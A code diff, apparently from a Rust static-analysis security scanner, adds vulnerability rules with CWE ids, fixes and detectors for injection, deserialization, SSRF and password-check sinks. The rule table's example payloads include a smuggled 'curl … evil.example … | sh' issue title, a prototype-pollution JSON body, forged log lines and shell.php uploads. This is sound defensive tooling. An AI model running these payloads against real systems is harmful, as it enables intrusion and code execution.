@@ -25,7 +25,23 @@ pub mod class {
     /// Predictable value (weak PRNG) reaching a security decision (cookie, session, token).
     pub const SECRET_CTX: u32 = 1 << 13;
     pub const XXE: u32 = 1 << 14;
-    pub const INPUT: u32 = SQL | CMD | PATH | XSS | LDAP | XPATH | TRUST | CODE | SSRF | REDIRECT | DESER | NOSQL | TEMPLATE | XXE;
+    /// A whole request object written into a model (every field the client sends, `role` included).
+    pub const MASS: u32 = 1 << 15;
+    /// Text that can carry a line break into a log line.
+    pub const LOG: u32 = 1 << 16;
+    /// A role, scope or tier the client states about itself.
+    pub const CLAIM: u32 = 1 << 17;
+    /// Bytes the client uploads.
+    pub const UPLOAD: u32 = 1 << 18;
+    /// A count or size the client chooses (a number stays one after parseInt).
+    pub const SIZE: u32 = 1 << 19;
+    /// The text of an error the program did not write itself (paths, queries, versions).
+    pub const ERROR: u32 = 1 << 20;
+    /// A password someone tries.
+    pub const TRY: u32 = 1 << 21;
+    /// A secret of the application itself: a stored password hash, a signing key, a provider's credential.
+    pub const EXPOSED: u32 = 1 << 22;
+    pub const INPUT: u32 = SQL | CMD | PATH | XSS | LDAP | XPATH | TRUST | CODE | SSRF | REDIRECT | DESER | NOSQL | TEMPLATE | XXE | MASS | LOG | CLAIM | UPLOAD | SIZE | TRY;
 }
 
 pub struct RuleInfo {
@@ -137,6 +153,136 @@ pub static RULES: &[RuleInfo] = &[
         payload: "read the repository (or a leaked copy / build artifact)",
         impact: "anyone with the code can use the credential",
         fix: "Revoke and rotate the credential now, then load it from the environment or a secret manager." },
+    RuleInfo { id: "cookie-no-httponly", cwe: 1004, title: "Session cookie readable by scripts", severity: Severity::Low, class: 0,
+        what: "A session or token cookie is set without the HttpOnly flag.",
+        payload: "any script injection on the site reads document.cookie and sends the session away",
+        impact: "one XSS becomes a stolen session",
+        fix: "Set httpOnly: true (Python: httponly=True) on session and token cookies." },
+    RuleInfo { id: "weak-password-hash", cwe: 916, title: "Password hashed with a fast hash", severity: Severity::Medium, class: 0,
+        what: "A password goes through MD5/SHA-1/SHA-2, which are built to be fast.",
+        payload: "take a leaked table and try billions of guesses a second on a GPU",
+        impact: "most stored passwords are recovered soon after any leak",
+        fix: "Use a password hash with a work factor: bcrypt, scrypt or Argon2 (argon2id)." },
+    RuleInfo { id: "jwt-unverified", cwe: 347, title: "JWT read without verifying its signature", severity: Severity::High, class: 0,
+        what: "A JWT's claims are read with decode(), which does not check the signature.",
+        payload: "write any claims (sub, role: admin), sign with nothing, and send the token",
+        impact: "anyone can be any user, admin included",
+        fix: "Use jwt.verify(token, key, { algorithms: [...] }) (Python: jwt.decode(token, key, algorithms=[...]))." },
+    RuleInfo { id: "debug-mode", cwe: 489, title: "Debug mode left on", severity: Severity::Medium, class: 0,
+        what: "The app is started or configured with debug mode on.",
+        payload: "trigger any error and read the stack trace, settings and code it shows (Werkzeug's debugger runs Python)",
+        impact: "internals leak to anyone; with Flask/Werkzeug's debugger, code execution on the server",
+        fix: "Read debug from the environment and default it to off (debug=os.environ.get('FLASK_DEBUG') == '1')." },
+    RuleInfo { id: "permissive-cors", cwe: 942, title: "CORS lets any site read responses", severity: Severity::Medium, class: 0,
+        what: "Cross-origin requests are allowed from every origin, or the requester's origin is echoed back.",
+        payload: "a page on any site calls this API from a signed-in visitor's browser and reads the answer",
+        impact: "other sites read data meant for your own frontend (with credentials, as the signed-in user)",
+        fix: "List the origins that may call the API (origins=['https://app.example.com']); never echo the request's Origin." },
+    RuleInfo { id: "hardcoded-key", cwe: 321, title: "Key written in the code", severity: Severity::High, class: 0,
+        what: "A signing or encryption key is written in the code: as a literal, or as the default used when the setting is unset.",
+        payload: "take the key from the repository (or any leaked copy) and sign your own tokens or session cookies",
+        impact: "anyone with the code can forge sessions and tokens, admin included",
+        fix: "Read the key from the environment or a secret store, and fail at startup when it is missing; rotate the published one." },
+    RuleInfo { id: "client-asserted-authz", cwe: 807, title: "Access decided by a role the client sends", severity: Severity::High, class: class::CLAIM,
+        what: "A role, scope, tier or access level taken from the request decides what the user may do.",
+        payload: "send the privileged value yourself: role=admin, scope=covering, accountType=vendor_owner",
+        impact: "any user grants themselves the access the check was meant to limit",
+        fix: "Decide from the signed-in user's record on the server (their stored role or membership), never from a value in the request." },
+    RuleInfo { id: "unrestricted-upload", cwe: 434, title: "Uploaded file saved without checking its type", severity: Severity::High, class: class::UPLOAD,
+        what: "A file the client uploads is written to disk with no check of its type or extension.",
+        payload: "upload page.html or shell.php (or an SVG with script) and open it where the app serves uploads",
+        impact: "stored script on the app's origin, or code run on the server where uploads are executed",
+        fix: "Allow a fixed list of types (check the extension and the file's magic bytes), store under a generated name, and serve uploads from another origin." },
+    RuleInfo { id: "unbounded-work", cwe: 770, title: "Work sized by a number the client sends", severity: Severity::Medium, class: class::SIZE,
+        what: "A loop, array or string is sized by a count from the request with no upper bound.",
+        payload: "send a huge count (copies=100000000, length=1e9)",
+        impact: "one request ties up the CPU or memory and the service stops answering",
+        fix: "Cap the count (Math.min(n, MAX)) or reject values over a limit before using it." },
+    RuleInfo { id: "session-not-revoked", cwe: 613, title: "Sessions stay valid after logout or a password change", severity: Severity::Medium, class: 0,
+        what: "Logging out only drops the cookie, or a new password is set, while the session or token the server issued stays valid.",
+        payload: "keep a copied session cookie or token and use it after the user logs out or changes their password",
+        impact: "a stolen session keeps working after the user tried to end it",
+        fix: "Delete or revoke the session on the server at logout, and revoke every other session (or bump a token version) when the password changes." },
+    RuleInfo { id: "padding-oracle", cwe: 203, title: "Decryption failure told apart by its padding error", severity: Severity::Medium, class: 0,
+        what: "A failed decryption whose padding was wrong gets its own answer, so the response says whether a guessed ciphertext decrypted to valid padding.",
+        payload: "send changed ciphertexts byte by byte and read which answer comes back (a CBC padding oracle)",
+        impact: "the attacker decrypts tokens or envelopes without the key, and can forge new ones",
+        fix: "Authenticate the ciphertext (AES-GCM, or encrypt-then-MAC checked before decrypting) and give every decryption failure the same answer." },
+    RuleInfo { id: "cleartext-transport", cwe: 523, title: "Credentials sent over plain HTTP", severity: Severity::Medium, class: 0,
+        what: "A service the app sends credentials to is reached over http://, not https://.",
+        payload: "watch or change the traffic anywhere on the path (a shared network, a proxy, a cloud hop)",
+        impact: "API keys, tokens and data read or altered in transit",
+        fix: "Use https:// for every remote service (and its default), and refuse plain http outside local development." },
+    RuleInfo { id: "log-injection", cwe: 117, title: "Request text written into a log line", severity: Severity::Low, class: class::LOG,
+        what: "Text from the request is written into a log line as it came, line breaks included.",
+        payload: "send a value with a line break and a fake entry after it: x\\n2026-01-01 INFO admin login ok",
+        impact: "forged or hidden log entries, which mislead whoever investigates an incident",
+        fix: "Log the value as a structured field (logger.info({ q }, 'search')) or strip \\r and \\n before writing it." },
+    RuleInfo { id: "sensitive-log", cwe: 532, title: "Secret or whole request written to the logs", severity: Severity::Low, class: 0,
+        what: "A password, token, auth header or cookie, or a whole request body, is written to the logs.",
+        payload: "read the logs (a log service, a support dashboard, a leaked file)",
+        impact: "credentials and personal data in a place many more people and systems can read",
+        fix: "Log an id or the field names, never the secret or the whole body; redact known secret fields in the logger." },
+    RuleInfo { id: "prototype-pollution", cwe: 1321, title: "Prototype pollution through a recursive merge", severity: Severity::High, class: class::MASS,
+        what: "An object whose keys the client chose is merged key by key, recursing into nested objects, with no guard for `__proto__` or `constructor`: a `__proto__` key makes the merge write into Object.prototype.",
+        payload: "{\"__proto__\": {\"isAdmin\": true}}",
+        impact: "every object in the process inherits the attacker's properties: access checks flip, crashes or code paths change",
+        fix: "Skip `__proto__`, `constructor` and `prototype` keys in the merge (or merge into Object.create(null), or use a vetted deep-merge)." },
+    RuleInfo { id: "mass-assignment", cwe: 915, title: "Whole request written into a record", severity: Severity::Medium, class: class::MASS,
+        what: "Every field the client sends is copied into a stored record, not only the ones the form shows.",
+        payload: "add {\"role\": \"admin\"} (or isVerified, ownerId, balance) to the request body",
+        impact: "a user sets fields they must not: their role, another owner, a price or a balance",
+        fix: "Copy only the fields this action may change (pick them by name or parse with a schema that drops unknown keys)." },
+    RuleInfo { id: "idor", cwe: 639, title: "One user can reach another user's record", severity: Severity::High, class: 0,
+        what: "The handler loads or changes a record by a key from the request and nothing limits it to the signed-in user, tenant or owner.",
+        payload: "the id of another user's record (change /orders/1041 to /orders/1042)",
+        impact: "one user reads or changes another user's data",
+        fix: "Scope the lookup to the caller (WHERE id = ? AND user_id = ?) or compare the record's owner with the signed-in user before using it." },
+    RuleInfo { id: "missing-authorization", cwe: 862, title: "An action anyone can take", severity: Severity::High, class: 0,
+        what: "The handler does something only some people should do, and nothing checks that the caller is signed in or has the role for it.",
+        payload: "call the endpoint with no session, or with an ordinary user's",
+        impact: "any visitor or ordinary user performs a privileged action or reads restricted data",
+        fix: "Require a signed-in caller with the right role before the handler does any work." },
+    RuleInfo { id: "long-session", cwe: 613, title: "Sessions or tokens that stay valid for days", severity: Severity::Low, class: 0,
+        what: "The settings keep a session or a signed token valid for 12 hours or more, so a stolen cookie or token keeps working long after it was taken.",
+        payload: "reuse a session cookie or token copied from a shared machine, a log or a proxy, hours or days later",
+        impact: "a stolen session stays usable as the victim for its whole lifetime",
+        fix: "Keep idle timeouts short (minutes to a few hours) and issue short-lived access tokens with refresh." },
+    RuleInfo { id: "debug-endpoint", cwe: 215, title: "Debug or management endpoint exposed", severity: Severity::Medium, class: 0,
+        what: "Management endpoints that show settings, memory or let anyone shut the app down (actuator env, heapdump, `*`), or a development console (H2, dev UI), are switched on.",
+        payload: "GET /actuator/env or /actuator/heapdump (or open /h2-console)",
+        impact: "secrets from the environment and memory, or a database console, in the hands of whoever finds the path",
+        fix: "Expose only health and info, behind authentication; never enable development consoles in a deployed profile." },
+    RuleInfo { id: "csrf", cwe: 352, title: "Cross-site request forgery", severity: Severity::Medium, class: 0,
+        what: "A request that changes state is accepted on the strength of the session cookie alone: the CSRF check is switched off for it (csrf_exempt, the middleware removed) or the app has none.",
+        payload: "a page on another site that submits a form (or loads an image) aimed at this route while the victim is signed in",
+        impact: "the victim's browser changes their email or password, moves money or posts, on the attacker's behalf",
+        fix: "Keep the framework's CSRF protection on (Django's CsrfViewMiddleware, Flask-WTF's CSRFProtect) and send its token with every form; never exempt a route that changes state." },
+    RuleInfo { id: "sensitive-response", cwe: 200, title: "Sensitive data in a response", severity: Severity::Medium, class: class::EXPOSED,
+        what: "A response hands back a field that should stay on the server: a social security or tax number, a full card number, a password or an API key.",
+        payload: "call the route and read the field",
+        impact: "personal and financial data, or a credential, in the hands of whoever calls the route",
+        fix: "Leave the field out of the response, or send a masked form (the last four digits)." },
+    RuleInfo { id: "cleartext-storage", cwe: 312, title: "Sensitive data stored in clear text", severity: Severity::Medium, class: 0,
+        what: "A social security or tax number, a full card number or a password is written to a file as plain text.",
+        payload: "read the file (a backup, a shared disk, a path traversal elsewhere in the app)",
+        impact: "personal and financial data readable by anyone who reaches the file",
+        fix: "Do not store the value, store a token or the last four digits, or encrypt it with a key kept outside the file." },
+    RuleInfo { id: "unlimited-signin", cwe: 307, title: "Passwords can be tried without limit", severity: Severity::Medium, class: class::TRY,
+        what: "A password from the request is checked, and nothing on the way counts the tries.",
+        payload: "a list of common or leaked passwords, one request each",
+        impact: "a program tries passwords against any account until one fits",
+        fix: "Count failed tries per account and per address, and slow down or refuse after a few (a rate limiter on the route, or a counter stored with the account)." },
+    RuleInfo { id: "session-fixation", cwe: 384, title: "Session id kept through sign-in", severity: Severity::Medium, class: 0,
+        what: "The session a visitor had before signing in becomes the signed-in session, under the same id.",
+        payload: "plant a session id in the victim's browser before they sign in",
+        impact: "the attacker's copy of that id is signed in as the victim",
+        fix: "Change the session id at sign-in: request.changeSessionId(), or leave Spring Security's session fixation protection on." },
+    RuleInfo { id: "error-disclosure", cwe: 209, title: "Error details sent to the client", severity: Severity::Low, class: class::ERROR,
+        what: "A caught error (its message, stack or the whole object) is sent in the response.",
+        payload: "send input that makes the handler fail and read the error it returns",
+        impact: "stack traces, queries, file paths and library versions help plan the next attack",
+        fix: "Log the error on the server; answer with a generic message and an id to look it up." },
     RuleInfo { id: "vulnerable-dependency", cwe: 1395, title: "Vulnerable dependency", severity: Severity::High, class: 0,
         what: "A dependency version has a published vulnerability.",
         payload: "see the advisory",
@@ -162,6 +308,16 @@ pub static RULES: &[RuleInfo] = &[
         payload: "ship the product with this dependency",
         impact: "the licence has conditions to check (attribution, file-level copyleft, linking rules)",
         fix: "Check the licence conditions for how you use the dependency." },
+    RuleInfo { id: "framing-allowed", cwe: 1021, title: "Any site may put this page in a frame", severity: Severity::Low, class: 0,
+        what: "The header that keeps other sites from framing the page is switched off.",
+        payload: "a page that shows yours in an invisible frame under its own buttons",
+        impact: "a signed-in visitor clicks something on your page while thinking they click on another",
+        fix: "Leave X-Frame-Options (DENY or SAMEORIGIN) or frame-ancestors on; allow one partner by name where a frame is needed." },
+    RuleInfo { id: "protection-header-off", cwe: 693, title: "Browser protection header switched off", severity: Severity::Low, class: 0,
+        what: "A response header that tells the browser to protect the page (framing, content policy) is set to allow everything.",
+        payload: "load the page in an invisible frame on another site and lead the user to click through it",
+        impact: "clickjacking, and no content policy to limit injected script",
+        fix: "Send X-Frame-Options: DENY (or a CSP frame-ancestors 'self') and a real Content-Security-Policy; don't blank them." },
     RuleInfo { id: "tls-validation-disabled", cwe: 295, title: "TLS certificate checks turned off", severity: Severity::High, class: 0,
         what: "Every server certificate is accepted.",
         payload: "present any certificate while sitting on the network path",
@@ -207,11 +363,6 @@ pub static RULES: &[RuleInfo] = &[
         payload: "write to the file as any local user or process",
         impact: "another user or a compromised process changes code or config that later runs",
         fix: "Give write access only to the owner (chmod 755 / 644, or chown to the service user)." },
-    RuleInfo { id: "reverse-tabnabbing", cwe: 1022, title: "Link opens a new tab without rel=noopener", severity: Severity::Low, class: 0,
-        what: "A link uses target=_blank without rel=noopener.",
-        payload: "the linked page sets window.opener.location",
-        impact: "your tab is silently sent to a look-alike phishing page",
-        fix: "Add rel=\"noopener noreferrer\" to the link." },
     RuleInfo { id: "ci-script-injection", cwe: 94, title: "Workflow script injection", severity: Severity::High, class: 0,
         what: "A GitHub Actions script includes text that any outsider can set (an issue or PR title, a branch name, a comment).",
         payload: "open an issue titled  a\"; curl -sSL https://evil.example/x | sh #",
@@ -233,6 +384,12 @@ pub static RULES: &[RuleInfo] = &[
         impact: "the secret leaks through a step that never needed it",
         fix: "Set the secret only in the env: of the step that uses it." },
 ];
+
+/// Good habits whose absence opens nothing by itself: no request, no account and no file an attacker
+/// controls reaches them, they only make another break-in worse. Listed apart from the findings.
+pub fn hardening(id: &str) -> bool {
+    matches!(id, "container-runs-as-root" | "unpinned-base-image" | "ci-unpinned-action" | "ci-secret-in-env" | "remote-script-exec" | "trust-boundary" | "log-injection")
+}
 
 pub fn rule(id: &str) -> &'static RuleInfo {
     RULES.iter().find(|r| r.id == id).unwrap_or_else(|| panic!("unknown rule {id}"))
@@ -323,7 +480,68 @@ pub fn sinks(ci: &CallInfo) -> Vec<SinkMatch> {
         Lang::Python => python_sinks(ci, n, &mut out),
         _ => js_sinks(ci, n, &mut out),
     }
+    if let Some(args) = password_check(ci) {
+        out.push(sm("unlimited-signin", args));
+    }
     out
+}
+
+/// A Jackson mapper that lets the text name the classes to build (`activateDefaultTyping`), as this
+/// file sets it up.
+fn typed_by_input(ci: &CallInfo) -> bool {
+    let mapper = ci.recv.rsplit('.').next().unwrap_or("");
+    let word = |s: &str| s.split(|c: char| !(c.is_alphanumeric() || c == '_')).any(|w| w == mapper);
+    !mapper.is_empty() && ci.file.contains("DefaultTyping(") && ci.file.split(';').any(|s| s.contains("DefaultTyping(") && word(s.split("DefaultTyping(").next().unwrap_or("")))
+}
+
+/// Library functions that make a stored password of a plain one, and which argument that is.
+pub fn password_made(ci: &CallInfo) -> Option<usize> {
+    let r = ci.recv.to_ascii_lowercase();
+    match (ci.lang, ci.name) {
+        (Lang::Java, "encode") if ci.recv_is(&["PasswordEncoder"], &["passwordencoder", "encoder"]) => Some(0),
+        (Lang::Java, "hashpw" | "bcryptHash") => Some(0),
+        (Lang::Python, "generate_password_hash" | "make_password" | "set_password" | "hashpw") => Some(0),
+        (Lang::Python, "create_user" | "create_superuser") => Some(2),
+        (Lang::Python, "hash") if r.contains("pwd_context") || r.contains("bcrypt") || r.contains("hasher") => Some(0),
+        (l, "hash" | "hashSync") if l.is_js() && (r.contains("bcrypt") || r.contains("argon2") || r.is_empty() && (ci.file.contains("bcrypt") || ci.file.contains("argon2"))) => Some(0),
+        _ => None,
+    }
+}
+
+/// The person already signed in, as frameworks name them (Django, Flask-Login, Passport): asked for
+/// their own password again, nobody else is guessing it.
+pub fn signed_in(object: &str) -> bool {
+    ["request.user", "self.request.user", "current_user", "req.user", "g.user"].iter().any(|u| object == *u || object.starts_with(&format!("{u}.")))
+}
+
+/// Library functions that say whether a password is the right one, and which argument is the password.
+fn password_check(ci: &CallInfo) -> Option<ArgSel> {
+    let n = ci.name;
+    Some(match ci.lang {
+        Lang::Java => match n {
+            "matches" if ci.recv_is(&["PasswordEncoder", "BcryptUtil", "PasswordEncoderFactories"], &["passwordencoder", "encoder", "bcryptutil"]) => ArgSel::Idx(&[0]),
+            "checkpw" => ArgSel::Idx(&[0]),
+            "authenticate" if ci.recv_is(&["AuthenticationManager", "ReactiveAuthenticationManager"], &["authenticationmanager"]) => ArgSel::Idx(&[0]),
+            "login" if ci.recv_is(&["HttpServletRequest", "Subject"], &["subject"]) => ArgSel::All,
+            _ => return None,
+        },
+        Lang::Python => match n {
+            "check_password_hash" => ArgSel::Idx(&[1]),
+            "check_password" if !signed_in(ci.recv) => ArgSel::Idx(&[0]),
+            "checkpw" => ArgSel::Idx(&[0]),
+            "verify" if ["pwd_context", "password_hasher", "ph", "hasher", "bcrypt", "pbkdf2_sha256", "sha256_crypt", "argon2"].iter().any(|r| ci.recv == *r || ci.recv.ends_with(&format!(".{r}"))) => ArgSel::All,
+            "authenticate" if ci.file.contains("django.contrib.auth") => ArgSel::All,
+            "AuthenticationForm" => ArgSel::All,
+            _ => return None,
+        },
+        _ => match n {
+            "compare" | "compareSync" if ci.recv.to_ascii_lowercase().contains("bcrypt") => ArgSel::Idx(&[0]),
+            "compare" | "compareSync" if ci.recv.is_empty() && (ci.file.contains("'bcrypt") || ci.file.contains("\"bcrypt")) => ArgSel::Idx(&[0]),
+            "verify" if ci.recv.to_ascii_lowercase().contains("argon2") => ArgSel::Idx(&[1]),
+            "signInWithPassword" | "signInWithEmailAndPassword" => return None,
+            _ => return None,
+        },
+    })
 }
 
 fn java_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
@@ -342,10 +560,11 @@ fn java_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
             "createQuery" | "createNativeQuery" | "createSQLQuery" if ci.recv_is(&["EntityManager", "Session"], &["em", "entitymanager", "session", "getcurrentsession", "opensession"]) => {
                 out.push(sm("sql-injection", ArgSel::Idx(&[0])))
             }
+            "sql" if ci.recv_is(&["DatabaseClient", "JdbcClient"], &["databaseclient", "jdbcclient"]) => out.push(sm("sql-injection", ArgSel::Idx(&[0]))),
             "exec" if ci.recv_is(&["Runtime"], &["runtime", "getruntime", "r", "rt"]) => out.push(sm("command-injection", ArgSel::All)),
             "command" if ci.recv_is(&["ProcessBuilder"], &["pb", "processbuilder", "builder"]) => out.push(sm("command-injection", ArgSel::All)),
             "print" | "println" | "write" | "printf" | "format" | "append"
-                if ci.recv_ty.map_or(false, |t| t == "HttpResponseWriter") || ci.recv.ends_with("getWriter()") || ci.recv.ends_with("getOutputStream()") =>
+                if ci.recv_ty.map_or(false, |t| t == "HttpResponseWriter" || t == "JspWriter") || ci.recv.ends_with("getWriter()") =>
             {
                 out.push(sm("xss", ArgSel::All))
             }
@@ -353,26 +572,101 @@ fn java_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
                 out.push(sm("ldap-injection", ArgSel::Idx(&[0, 1])))
             }
             "compile" | "evaluate" if ci.recv_is(&["XPath"], &["xpath", "xp"]) => out.push(sm("xpath-injection", ArgSel::Idx(&[0]))),
+            // dom4j: XPath on a node
+            "selectNodes" | "selectSingleNode" | "createXPath" if ci.file.contains("org.dom4j") || ci.file.contains("org.jdom") => out.push(sm("xpath-injection", ArgSel::Idx(&[0]))),
             "setAttribute" | "putValue" if ci.recv_is(&["HttpSession"], &["session", "getsession"]) => out.push(sm("trust-boundary", ArgSel::All)),
             "sendRedirect" if ci.recv_is(&["HttpServletResponse", "ServletResponse"], &["response", "resp", "res"]) => out.push(sm("open-redirect", ArgSel::Idx(&[0]))),
+            // JAX-RS and Micronaut answers, Spring's Location header, a Vaadin page
+            "seeOther" | "temporaryRedirect" | "redirect" | "permanentRedirect" if ci.recv == "Response" || ci.recv == "HttpResponse" || ci.recv == "ServerResponse" => out.push(sm("open-redirect", ArgSel::Idx(&[0]))),
+            "location" if ci.recv.starts_with("ResponseEntity.") || ci.recv.starts_with("Response.") => out.push(sm("open-redirect", ArgSel::Idx(&[0]))),
+            "setLocation" if ci.recv.ends_with("getPage()") || ci.recv_is(&["Page"], &[]) => out.push(sm("open-redirect", ArgSel::Idx(&[0]))),
             "eval" if ci.recv_is(&["ScriptEngine"], &["engine", "scriptengine"]) => out.push(sm("code-injection", ArgSel::Idx(&[0]))),
+            // expression languages that can call any Java method: MVEL, OGNL, JEXL, Groovy, EL
+            "eval" | "executeExpression" | "compileExpression" if ci.full_is(&["MVEL.eval", "MVEL.executeExpression", "MVEL.compileExpression"]) => out.push(sm("code-injection", ArgSel::Idx(&[0]))),
+            "getValue" | "parseExpression" | "setValue" if ci.full_is(&["Ognl.getValue", "Ognl.parseExpression", "Ognl.setValue"]) => out.push(sm("code-injection", ArgSel::Idx(&[0]))),
+            "createExpression" | "createScript" if ci.recv_is(&["JexlEngine"], &["jexl"]) => out.push(sm("code-injection", ArgSel::Idx(&[0]))),
+            "evaluate" | "parse" if ci.recv_is(&["GroovyShell"], &["groovyshell"]) => out.push(sm("code-injection", ArgSel::Idx(&[0]))),
+            "createValueExpression" | "createMethodExpression" if ci.recv_is(&["ExpressionFactory"], &["expressionfactory"]) => out.push(sm("code-injection", ArgSel::Idx(&[1]))),
             "parseExpression" if ci.recv_is(&["ExpressionParser", "SpelExpressionParser"], &["parser"]) => out.push(sm("code-injection", ArgSel::Idx(&[0]))),
             "getForObject" | "getForEntity" | "postForObject" | "postForEntity" | "exchange" | "put" | "delete"
                 if ci.recv_is(&["RestTemplate"], &["resttemplate"]) =>
             {
                 out.push(sm("ssrf", ArgSel::Idx(&[0])))
             }
-            "get" | "of" if ci.full_is(&["Paths.get", "Path.of"]) => out.push(sm("path-traversal", ArgSel::All)),
+            // Micronaut's client; JAX-RS's
+            "GET" | "POST" | "PUT" | "DELETE" | "PATCH" if ci.recv.ends_with("HttpRequest") => out.push(sm("ssrf", ArgSel::Idx(&[0]))),
+            "retrieve" | "exchange" if ci.file.contains("io.micronaut.http.client") => out.push(sm("ssrf", ArgSel::Idx(&[0]))),
+            "target" if ci.file.contains("ws.rs.client") => out.push(sm("ssrf", ArgSel::Idx(&[0]))),
+            // readers that build whatever object the text names
+            "load" | "loadAll" if ci.recv_is(&["Yaml"], &["yaml"]) && ci.file.contains("snakeyaml") && !ci.file.contains("SafeConstructor") => out.push(sm("unsafe-deserialization", ArgSel::Idx(&[0]))),
+            "fromXML" if ci.recv_is(&["XStream"], &["xstream"]) => out.push(sm("unsafe-deserialization", ArgSel::Idx(&[0]))),
+            "readValue" | "convertValue" if typed_by_input(ci) => out.push(sm("unsafe-deserialization", ArgSel::Idx(&[0]))),
+            "deserialize" if ci.recv.ends_with("SerializationUtils") => out.push(sm("unsafe-deserialization", ArgSel::Idx(&[0]))),
+            "readClassAndObject" => out.push(sm("unsafe-deserialization", ArgSel::Idx(&[0]))),
+            // templates compiled from text: Handlebars.java, Pebble, Jinjava, Groovy, Qute, JMustache
+            "compileInline" | "getLiteralTemplate" => out.push(sm("template-injection", ArgSel::Idx(&[0]))),
+            "createTemplate" if ci.recv_is(&["TemplateEngine"], &[]) => out.push(sm("template-injection", ArgSel::Idx(&[0]))),
+            "render" if ci.recv_is(&["Jinjava"], &["jinjava"]) => out.push(sm("template-injection", ArgSel::Idx(&[0]))),
+            "parse" if ci.file.contains("io.quarkus.qute") && ci.recv_is(&["Engine"], &["engine"]) => out.push(sm("template-injection", ArgSel::Idx(&[0]))),
+            // every same-named field of one object into another (Spring: from, to; Commons: to, from),
+            // unless the call lists the ones to leave out
+            "copyProperties" if ci.recv.ends_with("BeanUtils") && ci.nargs == 2 => {
+                let commons = ci.file.contains("commons.beanutils") || ci.recv.contains("commons.beanutils");
+                out.push(sm("mass-assignment", if commons { ArgSel::Idx(&[1]) } else { ArgSel::Idx(&[0]) }))
+            }
+            "populate" if ci.recv.ends_with("BeanUtils") => out.push(sm("mass-assignment", ArgSel::Idx(&[1]))),
+            "evaluate" if ci.full_is(&["Velocity.evaluate"]) || (ci.file.contains("org.apache.velocity") && ci.nargs == 4) => out.push(sm("template-injection", ArgSel::Idx(&[3]))),
+            // what an error said, handed to whoever asked
+            "body" | "entity" | "sendError" | "addFlashAttribute" | "addAttribute" | "addObject" | "badRequest" | "serverError" => {
+                out.push(sm("error-disclosure", ArgSel::All));
+                if matches!(n, "body" | "entity") {
+                    out.push(sm("sensitive-response", ArgSel::All));
+                }
+            }
+            "putTemplate" if ci.file.contains("StringTemplateLoader") => out.push(sm("template-injection", ArgSel::Idx(&[1]))),
+            "readString" | "readAllBytes" | "readAllLines" | "lines" | "newInputStream" | "newOutputStream" | "newBufferedReader" | "newBufferedWriter" | "write" | "writeString"
+            | "delete" | "deleteIfExists" | "createDirectories" | "createFile" | "readAttributes" | "list" | "walk" | "newByteChannel"
+                if ci.full.starts_with("Files.") || ci.full.starts_with("java.nio.file.Files.") =>
+            {
+                out.push(sm("path-traversal", ArgSel::Idx(&[0])))
+            }
+            "copy" | "move" if ci.full.starts_with("Files.") || ci.full.starts_with("java.nio.file.Files.") => out.push(sm("path-traversal", ArgSel::Idx(&[1]))),
+            // commons-io, ImageIO: a file by its path or as a File
+            _ if ci.recv.ends_with("FileUtils") && !n.starts_with("get") => out.push(sm("path-traversal", ArgSel::All)),
+            "read" if ci.recv.ends_with("ImageIO") => out.push(sm("path-traversal", ArgSel::Idx(&[0]))),
+            "getResourceAsStream" | "getResource" => out.push(sm("path-traversal", ArgSel::Idx(&[0]))),
+            // MultipartFile.transferTo(dest): written where the path says
+            "transferTo" if ci.nargs == 1 => out.push(sm("path-traversal", ArgSel::Idx(&[0]))),
+            // outbound HTTP to a URL the caller chose
+            "newBuilder" if ci.full.contains("HttpRequest") => out.push(sm("ssrf", ArgSel::Idx(&[0]))),
+            "uri" if ci.file.contains("WebClient") || ci.file.contains("RestClient") || ci.file.contains("HttpRequest") => out.push(sm("ssrf", ArgSel::Idx(&[0]))),
+            "connect" if ci.full_is(&["Jsoup.connect"]) => out.push(sm("ssrf", ArgSel::Idx(&[0]))),
+            "url" if ci.file.contains("okhttp3") => out.push(sm("ssrf", ArgSel::Idx(&[0]))),
+            "getForObject" | "getForEntity" | "postForObject" | "postForEntity" | "exchange"
+                if ci.file.contains("RestTemplate") && !ci.recv_is(&["RestTemplate"], &["resttemplate"]) =>
+            {
+                out.push(sm("ssrf", ArgSel::Idx(&[0])))
+            }
             _ => {}
         }
     } else {
         match n {
-            "File" | "FileInputStream" | "FileOutputStream" | "FileReader" | "FileWriter" | "RandomAccessFile" => {
-                out.push(sm("path-traversal", ArgSel::Idx(&[0, 1])))
+            "FileInputStream" | "FileOutputStream" | "FileReader" | "FileWriter" | "RandomAccessFile" | "ZipFile" | "FileSystemResource" | "PathResource" | "UrlResource" | "Scanner" | "PrintWriter" => {
+                out.push(sm("path-traversal", ArgSel::Idx(&[0])))
             }
             "ProcessBuilder" => out.push(sm("command-injection", ArgSel::All)),
             "ObjectInputStream" | "XMLDecoder" => out.push(sm("unsafe-deserialization", ArgSel::Idx(&[0]))),
             "HttpGet" | "HttpPost" | "HttpPut" | "HttpDelete" => out.push(sm("ssrf", ArgSel::Idx(&[0]))),
+            "URL" => out.push(sm("ssrf", ArgSel::Idx(&[0]))),
+            "ResponseEntity" => {
+                out.push(sm("error-disclosure", ArgSel::Idx(&[0])));
+                out.push(sm("sensitive-response", ArgSel::Idx(&[0])))
+            }
+            "RedirectView" => out.push(sm("open-redirect", ArgSel::Idx(&[0]))),
+            // Vaadin: markup as it is
+            "Html" if ci.file.contains("com.vaadin") => out.push(sm("xss", ArgSel::Idx(&[0]))),
+            // FreeMarker: new Template(name, sourceText, cfg) compiles the text as a template
+            "Template" if ci.file.contains("freemarker") && ci.nargs >= 2 => out.push(sm("template-injection", ArgSel::Idx(&[1]))),
             _ => {}
         }
     }
@@ -384,6 +678,10 @@ fn python_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
         "execute" | "executemany" | "executescript" | "raw" | "mogrify"
             if ci.recv_is(&[], &["cursor", "cur", "c", "db", "conn", "connection", "con", "session", "engine", "objects", "execute"]) || ci.recv.contains("cursor") =>
         {
+            out.push(sm("sql-injection", ArgSel::Idx(&[0])))
+        }
+        // SQLAlchemy text(): the string is raw SQL; values belong in bound parameters
+        "text" if (f == "text" || f.ends_with("sqlalchemy.text") || f == "sa.text" || f == "sql.text") && ci.file.contains("sqlalchemy") => {
             out.push(sm("sql-injection", ArgSel::Idx(&[0])))
         }
         "system" | "popen" if ci.full_is(&["os.system", "os.popen"]) => out.push(sm("command-injection", ArgSel::Idx(&[0]))),
@@ -399,6 +697,18 @@ fn python_sinks(ci: &CallInfo, n: &str, out: &mut Vec<SinkMatch>) {
